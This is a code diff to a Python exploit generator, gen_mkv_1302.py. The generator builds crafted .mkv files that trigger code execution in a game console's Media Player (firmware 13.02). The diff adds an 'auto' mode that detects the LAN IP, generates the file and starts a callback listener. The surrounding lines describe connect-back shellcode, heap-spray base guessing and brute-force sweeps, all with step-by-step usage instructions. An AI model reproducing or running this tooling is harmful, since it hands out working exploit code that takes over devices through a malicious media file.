@@ -29,6 +29,9 @@ THREE TEST STAGES (run them in this order, see TUTORIAL_1302.md):
 
 Usage examples:
   python3 gen_mkv_1302.py stage0
+  python3 gen_mkv_1302.py auto                     <- easiest: detect IP,
+                                                      generate, listen, all
+                                                      in one command
   python3 gen_mkv_1302.py diag --ip 192.168.1.50
   python3 gen_mkv_1302.py sweep --ip 192.168.1.50 --count 32
   python3 gen_mkv_1302.py final --ip 192.168.1.50 --variant direct
@@ -236,8 +239,11 @@ def cmd_diag(args):
     print(f"    shellcode        : {len(sc)} bytes, callback to {ip}:{port}")
     print()
     print("STAGE 1 -- code-execution probe.")
-    print(f"  1. On your PC:  python3 listener_1302.py --port {port}")
-    print(f"     (allow inbound TCP {port} in the PC firewall if asked)")
+    if getattr(args, "auto_hint", False):
+        print("  1. (listener is ALREADY starting in this window -- no second step)")
+    else:
+        print(f"  1. On your PC:  python3 listener_1302.py --port {port}")
+        print(f"     (allow inbound TCP {port} in the PC firewall if asked)")
     print("  2. Copy the .mkv to the root of a USB stick, play it in Media Player.")
     print("  3. If the listener prints 'MP132' -> the 13.02 Media Player EXECUTED")
     print("     OUR CODE. That is the answer you were looking for.")
@@ -288,6 +294,60 @@ def cmd_final(args):
     print("     guaranteed -- that is what makes it an experiment.")
 
 
+def detect_lan_ip():
+    """Find this machine's LAN IP -- the address the console will see.
+    A UDP connect() sends no packets; it just picks the outgoing interface,
+    so this works even with no internet at all. Works in Termux too."""
+    import socket as _s
+    for probe in (("8.8.8.8", 80), ("1.1.1.1", 80)):
+        try:
+            c = _s.socket(_s.AF_INET, _s.SOCK_DGRAM)
+            c.connect(probe)
+            ip = c.getsockname()[0]
+            c.close()
+            if ip and not ip.startswith("127."):
+                return ip
+        except Exception:
+            pass
+    try:
+        ip = _s.gethostbyname(_s.gethostname())
+        if ip and not ip.startswith("127."):
+            return ip
+    except Exception:
+        pass
+    return None
+
+
+def cmd_auto(args):
+    """One command: detect LAN IP -> generate the MKV -> run the listener.
+    Ideal on a phone running Termux (PS4 connected to the phone's hotspot)."""
+    import types
+    ip = args.ip or detect_lan_ip()
+    if not ip:
+        raise SystemExit("[!] could not auto-detect the LAN IP -- pass it "
+                         "with --ip (e.g. --ip 192.168.1.50)")
+    print(f"[*] LAN IP detected: {ip}   (override with --ip)")
+    print(f"[*] listener port : {args.port}")
+    print()
+    ns = types.SimpleNamespace(ip=ip, port=args.port, base=args.base,
+                               variant="direct", becore_base=None,
+                               call_rbx_off=hex(BECORE_CALL_RBX_OFF_1404),
+                               output=None, auto_hint=True)
+    if args.stage == "1":
+        cmd_diag(ns)
+    else:
+        cmd_final(ns)
+    print()
+    print("=" * 62)
+    print("Listener starts NOW in this same window. Leave it running, copy")
+    print("the .mkv to the USB stick (root), and play it on the console.")
+    print("Ctrl-C stops everything.")
+    print("=" * 62)
+    print()
+    from listener_1302 import main as listener_main
+    listener_main(port=args.port)
+
+
 def main():
     ap = argparse.ArgumentParser(description=__doc__,
                                  formatter_class=argparse.RawDescriptionHelpFormatter)
@@ -314,6 +374,16 @@ def main():
         p.add_argument("--output", "-o", default=None)
         p.set_defaults(fn=fn)
 
+    p = sub.add_parser("auto", help="detect IP + generate + listen, one command")
+    p.add_argument("--stage", choices=["1", "2"], default="1",
+                   help="1 = code-exec diag file (default), 2 = full experiment")
+    p.add_argument("--ip", default=None,
+                   help="LAN IP (default: auto-detect -- works in Termux and "
+                        "with a phone hotspot)")
+    p.add_argument("--port", type=int, default=9091)
+    p.add_argument("--base", type=lambda x: int(x, 0), default=SPRAY_BASE_DEFAULT,
+                   help="spray base guess (default 0x100000000)")
+
     p = sub.add_parser("sweep", help="spray-base bruteforce for the diag stage")
     p.add_argument("--ip", required=True)
     p.add_argument("--port", type=int, default=9091)
@@ -326,7 +396,8 @@ def main():
     p.add_argument("--dir", default="sweep_diag")
 
     args = ap.parse_args()
-    {"stage0": cmd_stage0, "sweep": cmd_sweep}.get(args.cmd, lambda a: a.fn(a))(args)
+    {"stage0": cmd_stage0, "sweep": cmd_sweep, "auto": cmd_auto}.get(
+        args.cmd, lambda a: a.fn(a))(args)
 
 
 if __name__ == "__main__":
